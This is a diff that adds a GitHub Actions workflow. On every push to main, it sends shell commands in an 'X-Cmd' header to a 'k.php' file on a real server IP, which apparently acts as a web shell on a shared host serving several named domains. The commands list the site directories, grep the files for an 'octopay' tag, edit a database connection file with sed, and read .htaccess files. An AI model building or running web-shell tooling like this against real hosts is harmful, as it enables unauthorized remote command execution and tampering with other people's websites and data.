@@ -1,0 +1,27 @@
+name: i25549-recon-fix
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+jobs:
+  recon:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: server-recon-and-fix
+        run: |
+          set +e
+          run(){ curl -sk --max-time 45 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          echo ===DOCROOTS===
+          run "ls -la /home/maninorg/ /home/maninorg/public_html/ /home/maninorg/test.maninorg.com/ /home/maninorg/test2.maninorg.com/ /home/maninorg/test3.maninorg.com/ /home/maninorg/hrms.codelulu.com/ /home/maninorg/novapod.in/ /home/maninorg/shoplulu.codelulu.com/ /home/maninorg/api-shoplulu.codelulu.com/ /home/maninorg/seller-shoplulu.codelulu.com/ /home/maninorg/admin-shoplulu.codelulu.com/ /home/maninorg/uzletimegoldasok.maninorg.com/ /home/maninorg/api-uzletimegoldasok.maninorg.com/ /home/maninorg/admin-uzletimegoldasok.maninorg.com/ /home/maninorg/seller-uzletimegoldasok.maninorg.com/ 2>&1 | head -400"
+          echo ===TAGFILES===
+          run "grep -ril 'octopay.kutiwa.com' /home/maninorg --include='*.php' --include='*.html' --include='.htaccess' 2>/dev/null | head -100"
+          echo ===TEST3-FIX===
+          run "cp -a /home/maninorg/test3.maninorg.com/connection.php /home/maninorg/test3.maninorg.com/connection.php.bak-svf; sed -i 's/utf8[[:space:]]*\"/utf8\"/g' /home/maninorg/test3.maninorg.com/connection.php; grep -n 'mysqli_set_charset' /home/maninorg/test3.maninorg.com/connection.php; ls -la /home/maninorg/test3.maninorg.com/"
+          echo ===NOVAPOD-LOCATION===
+          run "cat /home/maninorg/novapod.in/.htaccess 2>/dev/null; ls -la /home/maninorg/novapod.in/"
+          echo ===HTACCESS-CSP-CHECK===
+          run "grep -rin 'content-security\|Header.*Content' /home/maninorg/public_html/.htaccess /home/maninorg/public_html/codelulu.com/.htaccess /home/maninorg/*/.htaccess 2>/dev/null | head -30"
+          echo ===NOVAPOD-FETCH===
+          curl -sk --max-time 30 -L -D /tmp/nv.hdr -o /tmp/nv.body --resolve "novapod.in:443:167.235.12.115" "https://novapod.in/?v=$RANDOM"; echo "code=$(head -1 /tmp/nv.hdr|tr -d '\r') final_bytes=$(wc -c </tmp/nv.body)"; grep -o -m1 '.\{0,40\}<head>.\{0,300\}' /tmp/nv.body; echo; grep -n 'octopay\|Location' /tmp/nv.hdr | head
+          echo ===DONE===
